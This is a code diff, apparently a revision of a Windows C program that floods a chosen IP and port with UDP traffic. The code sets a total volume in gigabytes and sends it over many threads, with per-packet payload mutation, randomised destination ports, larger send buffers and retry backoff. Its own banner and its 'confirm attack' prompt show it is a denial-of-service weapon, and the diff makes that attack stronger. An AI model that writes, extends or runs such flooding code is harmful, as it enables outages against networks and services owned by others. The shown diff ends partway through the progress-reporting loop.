@@ -10,23 +10,74 @@
 #include <stdarg.h>
 #include <limits.h>
 #include <errno.h>
+#include <math.h>
 #include <io.h>
 #include <windows.h>
 #include <winsock2.h>
 #include <ws2tcpip.h>
+#include <mmsystem.h>
 #include <process.h>
 #include <stdbool.h>
 
 #pragma comment(lib, "ws2_32.lib")
+#pragma comment(lib, "winmm.lib")
 
 // ======================== 常量 ========================
-#define MAX_BURST_SIZE 256          // 防止栈溢出
-#define MAX_THREADS 1024            // 防止创建海量线程
-#define MAX_RATE_LIMIT 3600.0       // 速率上限（秒）
-#define STAT_FLUSH_INTERVAL 32      // 每 N 包上报一次（比 burst 更细）
-#define MAX_GB 1048576.0            // 1 PB，超过直接拒绝
+#define MAX_BURST_SIZE          256
+#define MAX_THREADS             1024
+#define MAX_RATE_LIMIT          3600.0
+#define STAT_FLUSH_INTERVAL     32
+#define MAX_GB                  1048576.0
+#define SNDBUF_SIZE             (4 * 1024 * 1024)
+#define ETA_WINDOW_SIZE         10
+#define PROGRESS_POLL_MS        250
+#define JOIN_TIMEOUT_MS         10000
 
-// ======================== 配置结构 ========================
+// 重试退避
+#define BACKOFF_INIT_US         10
+#define BACKOFF_MAX_US          1000
+#define BUSYWAIT_THRESHOLD_US   1000  // 超过此值用 Sleep
+
+// ======================== 平台层 ========================
+// 自实现 strdup（避免 Windows 专属 _strdup）
+static char *my_strdup(const char *s) {
+    if (!s) return NULL;
+    size_t len = strlen(s) + 1;
+    char *p = (char *)malloc(len);
+    if (p) memcpy(p, s, len);
+    return p;
+}
+
+// 单调纳秒级时间（基于 QPC）
+static double now_seconds(void) {
+    static LARGE_INTEGER freq;
+    static int init = 0;
+    if (!init) {
+        QueryPerformanceFrequency(&freq);
+        init = 1;
+    }
+    LARGE_INTEGER t;
+    QueryPerformanceCounter(&t);
+    return (double)t.QuadPart / (double)freq.QuadPart;
+}
+
+// 精确忙等 us 微秒
+static void busy_wait_us(int us) {
+    if (us <= 0) return;
+    if (us >= BUSYWAIT_THRESHOLD_US) {
+        Sleep((DWORD)(us / 1000));
+        return;
+    }
+    LARGE_INTEGER freq, start, now;
+    QueryPerformanceFrequency(&freq);
+    QueryPerformanceCounter(&start);
+    LONGLONG target = (LONGLONG)us * freq.QuadPart / 1000000;
+    do {
+        QueryPerformanceCounter(&now);
+    } while ((now.QuadPart - start.QuadPart) < target);
+}
+
+// ======================== 配置 ========================
 typedef struct {
     char *target_ip;
     int target_port;
@@ -46,28 +97,32 @@ typedef struct {
 
 static Config g_config;
 
-// ======================== 共享统计（原子操作） ========================
-// 注意：使用 Interlocked 系列，必须 64 位对齐
+// ======================== 全局统计（原子操作） ========================
 static volatile LONG64 total_sent = 0;
 static volatile LONG64 total_bytes = 0;
 static volatile LONG64 total_dropped = 0;
 
-// 停止标志用 LONG + Interlocked，保证多线程可见性
 static volatile LONG stop_flag = 0;
 
-#define SET_STOP()      InterlockedExchange(&stop_flag, 1)
-#define IS_STOPPED()    (InterlockedCompareExchange(&stop_flag, 0, 0) != 0)
-#define GET_SENT()      InterlockedCompareExchange64(&total_sent, 0, 0)
-#define GET_BYTES()     InterlockedCompareExchange64(&total_bytes, 0, 0)
-#define GET_DROPPED()   InterlockedCompareExchange64(&total_dropped, 0, 0)
+// 错误分类（5 类）
+static volatile LONG64 err_wouldblock = 0;
+static volatile LONG64 err_net_unreach = 0;
+static volatile LONG64 err_host_unreach = 0;
+static volatile LONG64 err_buffer_full = 0;
+static volatile LONG64 err_other = 0;
 
-// ======================== 预分配地址 ========================
+#define SET_STOP()          InterlockedExchange(&stop_flag, 1)
+#define IS_STOPPED()        (InterlockedCompareExchange(&stop_flag, 0, 0) != 0)
+#define GET_SENT()          InterlockedCompareExchange64(&total_sent, 0, 0)
+#define GET_BYTES()         InterlockedCompareExchange64(&total_bytes, 0, 0)
+#define GET_DROPPED()       InterlockedCompareExchange64(&total_dropped, 0, 0)
+
+// ======================== 预分配地址数组 ========================
 static struct sockaddr_in *port_addrs = NULL;
 
 // ======================== 日志 ========================
 static FILE *log_fp = NULL;
 
-// 修复：两次 va_start 必须各自 va_end
 static void log_msg(const char *fmt, ...) {
     va_list args;
     va_start(args, fmt);
@@ -93,12 +148,11 @@ static BOOL WINAPI console_ctrl_handler(DWORD ctrl_type) {
     return FALSE;
 }
 
-// ======================== 清屏 ========================
+// ======================== 清屏 / 横幅 ========================
 static void clear_screen(void) {
     system("cls");
 }
 
-// ======================== 横幅 ========================
 static void show_banner(void) {
     clear_screen();
     printf("MMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMM   Sucodesu\n");
@@ -114,10 +168,7 @@ static void show_banner(void) {
     printf("你正在跨越法律和道德的边界。请立即退出，或等待 3 秒后启动。\n");
     printf("====================================================\n");
     Sleep(1000);
-    for (int i = 3; i > 0; i--) {
-        printf("%d\n", i);
-        Sleep(1000);
-    }
+    for (int i = 3; i > 0; i--) { printf("%d\n", i); Sleep(1000); }
     printf("启动中...\n");
     Sleep(500);
 
@@ -138,18 +189,18 @@ static void show_banner(void) {
 static void print_usage(const char *prog) {
     fprintf(stderr,
         "用法: %s -t <目标IP> -p <端口> -g <GB> [选项]\n"
-        "  -t, --target        目标 IP 地址\n"
+        "  -t, --target        目标 IP\n"
         "  -p, --port          目标 UDP 端口\n"
         "  -g, --gb            总流量（GB）\n"
         "  -P, --processes     线程数（默认 4，最大 %d）\n"
         "  -T  --threads       同 -P\n"
-        "  -b, --burst         每突发包数（最大 %d，默认 50）\n"
-        "  -r, --rate          速率限制（每突发秒数，默认 0，最大 %.0f）\n"
-        "  -d, --duration      攻击持续时间（秒，0 表示直到发完）\n"
+        "  -b, --burst         每令牌桶突发包数（默认 50，最大 %d）\n"
+        "  -r, --rate          每突发秒数（令牌桶补充，默认 0，最大 %.0f）\n"
+        "  -d, --duration      持续时间（秒，0 表示直到发完）\n"
         "  -s, --src-port      源端口基数（每个线程偏移）\n"
         "      --size          包大小（字节，64-65507，默认 1490）\n"
         "      --random-port   每个包随机目标端口\n"
-        "      --no-prealloc   禁用预分配（节省内存，性能略降）\n"
+        "      --no-prealloc   禁用预分配\n"
         "      --log           日志文件路径\n"
         "      --no-interactive跳过确认\n"
         "      --max-retries   最大重试次数（默认 3）\n"
@@ -185,9 +236,7 @@ static bool parse_double(const char *s, double minv, double maxv, double *out) {
 
 // ======================== 参数解析 ========================
 static void parse_args(int argc, char **argv) {
-    g_config.target_ip = NULL;
-    g_config.target_port = 0;
-    g_config.total_packets = 0;
+    memset(&g_config, 0, sizeof(g_config));
     g_config.packet_size = 1490;
     g_config.num_threads = 4;
     g_config.burst_size = 50;
@@ -196,7 +245,6 @@ static void parse_args(int argc, char **argv) {
     g_config.src_port_base = -1;
     g_config.random_target_port = false;
     g_config.no_prealloc = false;
-    g_config.log_file = NULL;
     g_config.no_interactive = false;
     g_config.max_retries = 3;
 
@@ -212,14 +260,13 @@ static void parse_args(int argc, char **argv) {
         else if (strcmp(arg, "-t") == 0 || strcmp(arg, "--target") == 0) {
             if (i + 1 >= argc) { fprintf(stderr, "-t 缺少参数\n"); exit(1); }
             free(g_config.target_ip);
-            g_config.target_ip = _strdup(argv[++i]);
+            g_config.target_ip = my_strdup(argv[++i]);
             if (!g_config.target_ip) { fprintf(stderr, "内存分配失败\n"); exit(1); }
         }
         else if (strcmp(arg, "-p") == 0 || strcmp(arg, "--port") == 0) {
             if (i + 1 >= argc) { fprintf(stderr, "-p 缺少参数\n"); exit(1); }
             if (!parse_int(argv[++i], 1, 65535, &ll_tmp)) {
-                fprintf(stderr, "-p 端口必须为 1-65535，实际: %s\n", argv[i]);
-                exit(1);
+                fprintf(stderr, "-p 端口必须为 1-65535，实际: %s\n", argv[i]); exit(1);
             }
             g_config.target_port = (int)ll_tmp;
         }
@@ -257,51 +304,37 @@ static void parse_args(int argc, char **argv) {
         else if (strcmp(arg, "-d") == 0 || strcmp(arg, "--duration") == 0) {
             if (i + 1 >= argc) { fprintf(stderr, "-d 缺少参数\n"); exit(1); }
             if (!parse_int(argv[++i], 0, 86400 * 7, &ll_tmp)) {
-                fprintf(stderr, "-d 持续时间必须为 0-604800 秒，实际: %s\n", argv[i]);
-                exit(1);
+                fprintf(stderr, "-d 持续时间必须为 0-604800 秒，实际: %s\n", argv[i]); exit(1);
             }
             g_config.duration = (int)ll_tmp;
         }
         else if (strcmp(arg, "-s") == 0 || strcmp(arg, "--src-port") == 0) {
             if (i + 1 >= argc) { fprintf(stderr, "-s 缺少参数\n"); exit(1); }
-            if (!parse_int(argv[++i], -1, 65535, &ll_tmp)) {
-                fprintf(stderr, "-s 源端口必须为 -1 或 1-65535，实际: %s\n", argv[i]);
-                exit(1);
-            }
-            if (ll_tmp == 0) {
-                fprintf(stderr, "-s 源端口不能为 0\n");
-                exit(1);
+            if (!parse_int(argv[++i], -1, 65535, &ll_tmp) || ll_tmp == 0) {
+                fprintf(stderr, "-s 源端口必须为 -1 或 1-65535，实际: %s\n", argv[i]); exit(1);
             }
             g_config.src_port_base = (int)ll_tmp;
         }
         else if (strcmp(arg, "--size") == 0) {
             if (i + 1 >= argc) { fprintf(stderr, "--size 缺少参数\n"); exit(1); }
             if (!parse_int(argv[++i], 64, 65507, &ll_tmp)) {
-                fprintf(stderr, "--size 包大小必须为 64-65507，实际: %s\n", argv[i]);
-                exit(1);
+                fprintf(stderr, "--size 包大小必须为 64-65507，实际: %s\n", argv[i]); exit(1);
             }
             g_config.packet_size = (int)ll_tmp;
         }
-        else if (strcmp(arg, "--random-port") == 0) {
-            g_config.random_target_port = true;
-        }
-        else if (strcmp(arg, "--no-prealloc") == 0) {
-            g_config.no_prealloc = true;
-        }
+        else if (strcmp(arg, "--random-port") == 0) { g_config.random_target_port = true; }
+        else if (strcmp(arg, "--no-prealloc") == 0)  { g_config.no_prealloc = true; }
         else if (strcmp(arg, "--log") == 0) {
             if (i + 1 >= argc) { fprintf(stderr, "--log 缺少参数\n"); exit(1); }
             free(g_config.log_file);
-            g_config.log_file = _strdup(argv[++i]);
+            g_config.log_file = my_strdup(argv[++i]);
             if (!g_config.log_file) { fprintf(stderr, "内存分配失败\n"); exit(1); }
         }
-        else if (strcmp(arg, "--no-interactive") == 0) {
-            g_config.no_interactive = true;
-        }
+        else if (strcmp(arg, "--no-interactive") == 0) { g_config.no_interactive = true; }
         else if (strcmp(arg, "--max-retries") == 0) {
             if (i + 1 >= argc) { fprintf(stderr, "--max-retries 缺少参数\n"); exit(1); }
             if (!parse_int(argv[++i], 0, 1000, &ll_tmp)) {
-                fprintf(stderr, "--max-retries 必须为 0-1000，实际: %s\n", argv[i]);
-                exit(1);
+                fprintf(stderr, "--max-retries 必须为 0-1000，实际: %s\n", argv[i]); exit(1);
             }
             g_config.max_retries = (int)ll_tmp;
         }
@@ -316,18 +349,60 @@ static void parse_args(int argc, char **argv) {
         print_usage(argv[0]);
     }
 
-    // 溢出安全的总包数计算
-    // gb 最大 1048576，packet_size 最小 64，结果最大约 1.7e13，远小于 LLONG_MAX
-    double total_bytes_d = gb * 1024.0 * 1024.0 * 1024.0;
-    double total_packets_d = total_bytes_d / (double)g_config.packet_size;
-    if (total_packets_d < 1.0 || total_packets_d > 9.0e15) {
-        fprintf(stderr, "流量换算后包数超出合理范围: %.0f\n", total_packets_d);
+    // long double 避免超大 GB 的浮点精度丢失
+    long double total_bytes_ld = (long double)gb * 1024.0L * 1024.0L * 1024.0L;
+    long double total_packets_ld = total_bytes_ld / (long double)g_config.packet_size;
+    if (total_packets_ld < 1.0L || total_packets_ld > 9.0e15L) {
+        fprintf(stderr, "流量换算后包数超出合理范围: %.0Lf\n", total_packets_ld);
         exit(1);
     }
-    g_config.total_packets = (long long)total_packets_d;
+    g_config.total_packets = (long long)total_packets_ld;
 }
 
-// ======================== 增量统计封装（消除重复代码） ========================
+// ======================== 令牌桶（每线程独立，无锁） ========================
+typedef struct {
+    double tokens;
+    double rate;        // 每秒令牌数
+    double capacity;
+    double last_refill;
+} TokenBucket;
+
+static void tb_init(TokenBucket *tb, double burst_seconds, int burst_size) {
+    if (burst_seconds > 0.0 && burst_size > 0) {
+        double rate = (double)burst_size / burst_seconds;
+        if (rate < 0.001) rate = 0.001;
+        tb->rate = rate;
+        tb->capacity = (double)burst_size * 2.0;
+    } else {
+        tb->rate = 0.0;
+        tb->capacity = 0.0;
+    }
+    tb->tokens = tb->capacity;
+    tb->last_refill = now_seconds();
+}
+
+// 获取 1 个令牌；返回 0 表示已获取，返回需要等待的 us
+static int tb_acquire(TokenBucket *tb) {
+    if (tb->rate <= 0.0) return 0;
+    double now = now_seconds();
+    double elapsed = now - tb->last_refill;
+    if (elapsed > 0) {
+        tb->tokens += elapsed * tb->rate;
+        if (tb->tokens > tb->capacity) tb->tokens = tb->capacity;
+        tb->last_refill = now;
+    }
+    if (tb->tokens >= 1.0) {
+        tb->tokens -= 1.0;
+        return 0;
+    }
+    double needed = 1.0 - tb->tokens;
+    double wait_s = needed / tb->rate;
+    int wait_us = (int)(wait_s * 1000000.0);
+    if (wait_us < 1) wait_us = 1;
+    return wait_us;
+}
+
+// ======================== 本地统计（每线程，增量） ========================
 typedef struct {
     long long sent;
     long long bytes;
@@ -335,37 +410,12 @@ typedef struct {
     long long last_sent;
     long long last_bytes;
     long long last_dropped;
-    long long last_flush;   // 上次 flush 时的已发送包数
+    long long last_flush;
 } LocalStats;
 
-static void stats_init(LocalStats *s) {
-    memset(s, 0, sizeof(*s));
-}
+static void ls_init(LocalStats *s) { memset(s, 0, sizeof(*s)); }
 
-// 每包发送成功后调用；达到阈值时批量 flush
-static void stats_after_send(LocalStats *s, int packet_size) {
-    s->sent++;
-    s->bytes += packet_size;
-    if (s->sent - s->last_flush >= STAT_FLUSH_INTERVAL) {
-        long long d_sent = s->sent - s->last_sent;
-        long long d_bytes = s->bytes - s->last_bytes;
-        long long d_dropped = s->dropped - s->last_dropped;
-        if (d_sent > 0)    InterlockedAdd64(&total_sent, d_sent);
-        if (d_bytes > 0)   InterlockedAdd64(&total_bytes, d_bytes);
-        if (d_dropped > 0) InterlockedAdd64(&total_dropped, d_dropped);
-        s->last_sent = s->sent;
-        s->last_bytes = s->bytes;
-        s->last_dropped = s->dropped;
-        s->last_flush = s->sent;
-    }
-}
-
-static void stats_after_drop(LocalStats *s) {
-    s->dropped++;
-}
-
-// 线程退出前必须调用，把剩余未 flush 的差值补上
-static void stats_final_flush(LocalStats *s) {
+static void ls_flush(LocalStats *s) {
     long long d_sent = s->sent - s->last_sent;
     long long d_bytes = s->bytes - s->last_bytes;
     long long d_dropped = s->dropped - s->last_dropped;
@@ -377,21 +427,44 @@ static void stats_final_flush(LocalStats *s) {
     s->last_dropped = s->dropped;
 }
 
-// ======================== 发送（仅对 WSAEWOULDBLOCK 重试） ========================
+static void ls_after_send(LocalStats *s, int pkt_size) {
+    s->sent++;
+    s->bytes += pkt_size;
+    if (s->sent - s->last_flush >= STAT_FLUSH_INTERVAL) {
+        ls_flush(s);
+        s->last_flush = s->sent;
+    }
+}
+
+static void ls_after_drop(LocalStats *s) { s->dropped++; }
+
+// ======================== 带指数退避的发送 ========================
+// 仅对 WSAEWOULDBLOCK 重试。退避：10us → 20us → ... → 1ms 上限。
+// 其他错误分类并立即计数。
 static bool send_with_retry(SOCKET sockfd, const void *buf, size_t len,
                             const struct sockaddr *dest, socklen_t addrlen,
                             int max_retries) {
     int attempts = 0;
+    int backoff_us = BACKOFF_INIT_US;
+
     while (attempts < max_retries) {
-        int n = sendto(sockfd, (const char*)buf, (int)len, 0, dest, addrlen);
+        int n = sendto(sockfd, (const char *)buf, (int)len, 0, dest, addrlen);
         if (n > 0) return true;
         if (n == SOCKET_ERROR) {
             int err = WSAGetLastError();
             if (err == WSAEWOULDBLOCK) {
+                InterlockedIncrement64(&err_wouldblock);
                 attempts++;
-                Sleep(1);
+                busy_wait_us(backoff_us);
+                backoff_us *= 2;
+                if (backoff_us > BACKOFF_MAX_US) backoff_us = BACKOFF_MAX_US;
                 continue;
             }
+            // 分类真实错误
+            if (err == WSAENETUNREACH)        InterlockedIncrement64(&err_net_unreach);
+            else if (err == WSAEHOSTUNREACH)  InterlockedIncrement64(&err_host_unreach);
+            else if (err == WSAENOBUFS)       InterlockedIncrement64(&err_buffer_full);
+            else                              InterlockedIncrement64(&err_other);
             return false;
         }
         attempts++;
@@ -409,45 +482,49 @@ static unsigned __stdcall sender_thread(void *arg) {
         return 1;
     }
 
-    // 关键修复：设为非阻塞，WSAEWOULDBLOCK 重试逻辑才有意义
+    // 非阻塞
     u_long nonblocking = 1;
-    if (ioctlsocket(sockfd, FIONBIO, &nonblocking) == SOCKET_ERROR) {
-        log_msg("线程 %ld: 设置非阻塞失败 (%d)\n", thread_id, WSAGetLastError());
+    ioctlsocket(sockfd, FIONBIO, &nonblocking);
+
+    // 增大发送缓冲区（减少 WSAEWOULDBLOCK）
+    int sndbuf = SNDBUF_SIZE;
+    if (setsockopt(sockfd, SOL_SOCKET, SO_SNDBUF,
+                   (const char *)&sndbuf, sizeof(sndbuf)) == SOCKET_ERROR) {
+        log_msg("线程 %ld: 设置 SO_SNDBUF 失败 (%d)\n", thread_id, WSAGetLastError());
     }
 
     // 绑定源端口
     if (g_config.src_port_base >= 0) {
         int src_port = g_config.src_port_base + (int)thread_id;
         if (src_port > 65535) {
-            log_msg("线程 %ld: 源端口 %d 超出范围，跳过绑定，使用随机端口\n",
+            log_msg("线程 %ld: 源端口 %d 超出范围，改用随机端口\n",
                     thread_id, src_port);
         } else {
-            struct sockaddr_in src_addr = {0};
-            src_addr.sin_family = AF_INET;
-            src_addr.sin_port = htons((u_short)src_port);
-            src_addr.sin_addr.s_addr = INADDR_ANY;
-            if (bind(sockfd, (struct sockaddr*)&src_addr, sizeof(src_addr)) == SOCKET_ERROR) {
-                log_msg("线程 %ld: 绑定端口 %d 失败 (%d)，使用随机端口\n",
+            struct sockaddr_in sa = {0};
+            sa.sin_family = AF_INET;
+            sa.sin_port = htons((u_short)src_port);
+            sa.sin_addr.s_addr = INADDR_ANY;
+            if (bind(sockfd, (struct sockaddr *)&sa, sizeof(sa)) == SOCKET_ERROR) {
+                log_msg("线程 %ld: 绑定端口 %d 失败 (%d)，改用随机端口\n",
                         thread_id, src_port, WSAGetLastError());
             }
         }
     }
 
-    // 目标地址
     struct sockaddr_in target_addr = {0};
     target_addr.sin_family = AF_INET;
     target_addr.sin_port = htons((u_short)g_config.target_port);
     inet_pton(AF_INET, g_config.target_ip, &target_addr.sin_addr);
 
-    // 载荷
-    unsigned char *payload = (unsigned char*)malloc(g_config.packet_size);
+    // 载荷缓冲
+    unsigned char *payload = (unsigned char *)malloc(g_config.packet_size);
     if (!payload) {
         closesocket(sockfd);
         log_msg("线程 %ld: malloc 失败\n", thread_id);
         return 1;
     }
 
-    // 独立种子（rand_s 返回密码学强度种子，再喂给 rand_r 加速生成）
+    // 填充随机数据
     unsigned int seed = 0;
     rand_s(&seed);
     seed ^= (unsigned int)GetTickCount() ^ (unsigned int)thread_id;
@@ -462,68 +539,97 @@ static unsigned __stdcall sender_thread(void *arg) {
     }
 
     LocalStats st;
-    stats_init(&st);
+    ls_init(&st);
+
+    TokenBucket tb;
+    tb_init(&tb, g_config.rate_limit, g_config.burst_size);
+
+    uint64_t pkt_counter = 0;
 
     while (!IS_STOPPED() && st.sent < packets_to_send) {
-        int to_send = g_config.burst_size;
-        if (st.sent + to_send > packets_to_send) {
-            to_send = (int)(packets_to_send - st.sent);
+        // 令牌桶：平滑限速（替代 burst+sleep）
+        int wait_us = tb_acquire(&tb);
+        if (wait_us > 0) {
+            busy_wait_us(wait_us);
+            continue;
         }
 
+        // 每包变异：尾 8 字节计数器，头 16 字节异或
+        if (g_config.packet_size >= 8) {
+            memcpy(payload + g_config.packet_size - 8, &pkt_counter, 8);
+        }
+        if (g_config.packet_size >= 24) {
+            for (int i = 0; i < 16; i++) {
+                payload[i] ^= (unsigned char)(seed & 0xFF);
+                seed = seed * 1103515245u + 12345u;
+            }
+        }
+        pkt_counter++;
+
+        // 选择目标地址
+        struct sockaddr_in ta = target_addr;
         if (g_config.random_target_port) {
-            for (int i = 0; i < to_send; i++) {
-                if (IS_STOPPED() || st.sent >= packets_to_send) break;
-                int port = 1 + (rand_r(&seed) % 65535);
-                if (g_config.no_prealloc || port_addrs == NULL) {
-                    target_addr.sin_port = htons((u_short)port);
-                } else {
-                    target_addr = port_addrs[port];
-                }
-                bool ok = send_with_retry(sockfd, payload, g_config.packet_size,
-                                          (struct sockaddr*)&target_addr,
-                                          sizeof(target_addr), g_config.max_retries);
-                if (ok) {
-                    stats_after_send(&st, g_config.packet_size);
-                } else {
-                    stats_after_drop(&st);
-                }
-            }
-        } else {
-            for (int i = 0; i < to_send; i++) {
-                if (IS_STOPPED() || st.sent >= packets_to_send) break;
-                bool ok = send_with_retry(sockfd, payload, g_config.packet_size,
-                                          (struct sockaddr*)&target_addr,
-                                          sizeof(target_addr), g_config.max_retries);
-                if (ok) {
-                    stats_after_send(&st, g_config.packet_size);
-                } else {
-                    stats_after_drop(&st);
-                }
+            int port = 1 + (rand_r(&seed) % 65535);
+            if (g_config.no_prealloc || port_addrs == NULL) {
+                ta.sin_port = htons((u_short)port);
+            } else {
+                ta = port_addrs[port];
             }
         }
 
-        // 每个 burst 结束都 flush 一次（保证 burst 边界数据不滞后）
-        stats_final_flush(&st);
-
-        if (g_config.rate_limit > 0.0) {
-            DWORD ms = (DWORD)(g_config.rate_limit * 1000.0);
-            if (ms == 0 && g_config.rate_limit > 0.0) ms = 1;
-            Sleep(ms);
+        bool ok = send_with_retry(sockfd, payload, g_config.packet_size,
+                                  (struct sockaddr *)&ta, sizeof(ta),
+                                  g_config.max_retries);
+        if (ok) {
+            ls_after_send(&st, g_config.packet_size);
+        } else {
+            ls_after_drop(&st);
         }
     }
 
-    stats_final_flush(&st);
-
+    ls_flush(&st);
     free(payload);
     closesocket(sockfd);
     return 0;
 }
 
+// ======================== ETA 滑动窗口 ========================
+typedef struct {
+    double times[ETA_WINDOW_SIZE];
+    long long sends[ETA_WINDOW_SIZE];
+    int idx;
+    int count;
+} EtaWindow;
+
+static void eta_init(EtaWindow *w) { memset(w, 0, sizeof(*w)); }
+
+static void eta_push(EtaWindow *w, double t, long long s) {
+    w->times[w->idx] = t;
+    w->sends[w->idx] = s;
+    w->idx = (w->idx + 1) % ETA_WINDOW_SIZE;
+    if (w->count < ETA_WINDOW_SIZE) w->count++;
+}
+
+static double eta_compute(EtaWindow *w, double now, long long sent, long long total) {
+    if (w->count < 2) return 0.0;
+    int oldest = (w->idx - w->count + ETA_WINDOW_SIZE) % ETA_WINDOW_SIZE;
+    double dt = now - w->times[oldest];
+    long long ds = sent - w->sends[oldest];
+    if (dt <= 0 || ds <= 0) return 0.0;
+    double rate = (double)ds / dt;
+    if (rate <= 0) return 0.0;
+    return (double)(total - sent) / rate;
+}
+
 // ======================== 主函数 ========================
 int main(int argc, char **argv) {
+    // 提升 Sleep 精度到 1ms
+    timeBeginPeriod(1);
+
     WSADATA wsa;
-    if (WSAStartup(MAKEWORD(2,2), &wsa) != 0) {
+    if (WSAStartup(MAKEWORD(2, 2), &wsa) != 0) {
         fprintf(stderr, "WSAStartup 失败\n");
+        timeEndPeriod(1);
         return 1;
     }
 
@@ -541,10 +647,8 @@ int main(int argc, char **argv) {
     }
 
     SetConsoleCtrlHandler(console_ctrl_handler, TRUE);
-
     show_banner();
 
-    // IP 校验
     struct sockaddr_in test_addr = {0};
     if (inet_pton(AF_INET, g_config.target_ip, &test_addr.sin_addr) != 1) {
         log_msg("[!] 无效的目标 IP。\n");
@@ -555,11 +659,10 @@ int main(int argc, char **argv) {
         goto cleanup;
     }
 
-    // 预分配
     if (g_config.random_target_port && !g_config.no_prealloc) {
-        port_addrs = (struct sockaddr_in*)malloc(65536 * sizeof(struct sockaddr_in));
+        port_addrs = (struct sockaddr_in *)malloc(65536 * sizeof(struct sockaddr_in));
         if (!port_addrs) {
-            log_msg("[!] 内存分配失败，将使用非预分配模式。\n");
+            log_msg("[!] 预分配失败，回退到非预分配模式。\n");
             g_config.no_prealloc = true;
         } else {
             memset(port_addrs, 0, 65536 * sizeof(struct sockaddr_in));
@@ -580,22 +683,22 @@ int main(int argc, char **argv) {
     if (g_config.src_port_base >= 0)
         log_msg("    源端口基数: %d (每个线程偏移)\n", g_config.src_port_base);
     if (g_config.rate_limit > 0.0)
-        log_msg("    速率限制: %.3f 秒/突发\n", g_config.rate_limit);
+        log_msg("    令牌桶速率: 每线程约 %.0f pps (burst=%d, 补充周期 %.3f 秒)\n",
+                g_config.burst_size / g_config.rate_limit, g_config.burst_size, g_config.rate_limit);
     if (g_config.duration > 0)
         log_msg("    持续时间: %d 秒\n", g_config.duration);
     if (g_config.random_target_port) {
-        log_msg("    随机目标端口: 开启");
-        if (port_addrs && !g_config.no_prealloc)
-            log_msg(" (使用预分配)\n");
-        else
-            log_msg(" (无预分配)\n");
+        log_msg("    随机目标端口: 开启%s\n",
+                (port_addrs && !g_config.no_prealloc) ? " (已预分配)" : "");
     }
     log_msg("    突发大小: %d\n", g_config.burst_size);
     log_msg("    最大重试: %d\n", g_config.max_retries);
-    log_msg("    非阻塞 socket: 已启用（WSAEWOULDBLOCK 重试有效）\n");
-    log_msg("    sendmmsg: 不支持 (Windows 降级为 sendto)\n");
+    log_msg("    SO_SNDBUF: %d 字节\n", SNDBUF_SIZE);
+    log_msg("    非阻塞 socket: 已启用\n");
+    log_msg("    注意: \"发送包数\" 表示内核缓冲区已接收，不代表抵达目标。\n");
+    log_msg("          UDP 不可靠，没有 ACK。\n");
+    log_msg("    sendmmsg: Windows 不支持（回退到 sendto 循环）\n");
 
-    // 交互确认（严格匹配 yes）
     if (!g_config.no_interactive) {
         printf("\n[!] 确认攻击 (yes/no): ");
         fflush(stdout);
@@ -604,7 +707,6 @@ int main(int argc, char **argv) {
             log_msg("[>] 已取消。\n");
             goto cleanup;
         }
-        // 去掉尾部换行
         char *nl = strchr(buf, '\n');
         if (nl) *nl = '\0';
         if (strcmp(buf, "yes") != 0) {
@@ -613,8 +715,7 @@ int main(int argc, char **argv) {
         }
     }
 
-    // 线程句柄
-    HANDLE *threads = (HANDLE*)malloc(g_config.num_threads * sizeof(HANDLE));
+    HANDLE *threads = (HANDLE *)malloc(g_config.num_threads * sizeof(HANDLE));
     if (!threads) {
         log_msg("[!] 线程分配失败\n");
         goto cleanup;
@@ -627,7 +728,7 @@ int main(int argc, char **argv) {
 
     int created = 0;
     for (int i = 0; i < g_config.num_threads; i++) {
-        threads[i] = (HANDLE)_beginthreadex(NULL, 0, sender_thread, (void*)(long)i, 0, NULL);
+        threads[i] = (HANDLE)_beginthreadex(NULL, 0, sender_thread, (void *)(long)i, 0, NULL);
         if (!threads[i]) {
             log_msg("[!] 创建线程 %d 失败\n", i);
             break;
@@ -637,37 +738,52 @@ int main(int argc, char **argv) {
 
     if (created < g_config.num_threads) {
         SET_STOP();
-        log_msg("[!] 部分线程创建失败，攻击终止。等待已创建线程退出...\n");
+        log_msg("[!] 部分线程创建失败，等待已创建线程退出...\n");
         if (created > 0) {
-            WaitForMultipleObjects(created, threads, TRUE, 5000);
+            WaitForMultipleObjects(created, threads, TRUE, JOIN_TIMEOUT_MS);
         }
         for (int i = 0; i < created; i++) {
-            if (threads[i]) CloseHandle(threads[i]);
+            if (threads[i]) {
+                // 先尝试优雅 join，必要时才强杀
+                DWORD rc = WaitForSingleObject(threads[i], 0);
+                if (rc == WAIT_TIMEOUT) {
+                    log_msg("[!] 强制终止卡死线程 %d\n", i);
+                    TerminateThread(threads[i], 1);
+                }
+                CloseHandle(threads[i]);
+            }
         }
         free(threads);
         goto cleanup;
     }
 
     // 进度监控
-    // 非 TTY 时用 \n 而不是 \r，避免日志重定向混乱
     int is_tty = _isatty(_fileno(stdout));
     char progress_end = is_tty ? '\r' : '\n';
+    EtaWindow eta_w;
+    eta_init(&eta_w);
+    DWORD last_poll_ms = GetTickCount();
 
     while (!IS_STOPPED()) {
         long long sent = GET_SENT();
         if (sent >= g_config.total_packets) break;
-        if (g_config.duration > 0) {
-            QueryPerformanceCounter(&now_ts);
-            double elapsed = (double)(now_ts.QuadPart - start_ts.QuadPart) / freq.QuadPart;
-            if (elapsed >= g_config.duration) {
-                SET_STOP();
-                break;
-            }
+
+        DWORD now_ms = GetTickCount();
+        if (now_ms - last_poll_ms < PROGRESS_POLL_MS) {
+            Sleep(10);
+            continue;
         }
+        last_poll_ms = now_ms;
+
+        QueryPerformanceCounter(&now_ts);
+        double elapsed = (double)(now_ts.QuadPart - start_ts.QuadPart) / freq.QuadPart;
+
+        if (g_config.duration > 0 && elapsed >= g_config.duration) {
+            SET_STOP();
+            break;
+        }
+
         if (sent > 0) {
-            QueryPerformanceCounter(&now_ts);
-            double elapsed = (double)(now_ts.QuadPart - start_ts.QuadPart) / freq.QuadPart;
-            if (elapsed < 0.001) elapsed = 0.001;
             double progress = (double)sent / g_config.total_packets * 100.0;
             int bar_len = 30;
             int filled = (int)(bar_len * progress / 100.0);
@@ -677,24 +793,32 @@ int main(int argc, char **argv) {
             memset(bar, '=', filled);
             memset(bar + filled, '-', bar_len - filled);
             bar[bar_len] = '\0';
-            double eta = (elapsed / (double)sent) * (double)(g_config.total_packets - sent);
+
+            eta_push(&eta_w, elapsed, sent);
+            double eta = eta_compute(&eta_w, elapsed, sent, g_config.total_packets);
             double rate = (double)sent / elapsed;
             double data_gb = (double)GET_BYTES() / (1024.0 * 1024 * 1024);
             long long dropped = GET_DROPPED();
+
